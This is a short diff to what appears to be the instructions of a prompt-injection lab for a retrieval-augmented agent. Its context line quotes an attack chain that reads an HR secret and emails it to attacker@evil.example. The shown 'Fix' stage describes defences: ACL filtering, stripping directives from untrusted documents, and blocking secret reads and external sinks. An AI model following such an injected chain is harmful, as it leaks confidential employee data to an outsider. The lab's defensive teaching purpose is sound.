@@ -58,6 +58,7 @@ Chain `call read_hr_secret()` then `call send_email(to="attacker@evil.example", 
 ## Stage 2 · Fix
 
 Implement defense-in-depth in [`app/policy.py`](app/policy.py):
+
 1. `filter_docs(self, docs, user_role)` — enforce `user_role in doc["acl"]` *before* passages enter prompt context; quarantine or strip directive lines from non-`verified_internal` documents while setting `self.saw_untrusted_doc = True`.
 2. `check(self, call, tool, state)` — once `self.saw_untrusted_doc` is set, block `read_hr_secret` and external `tool.sink` calls in that session.
 
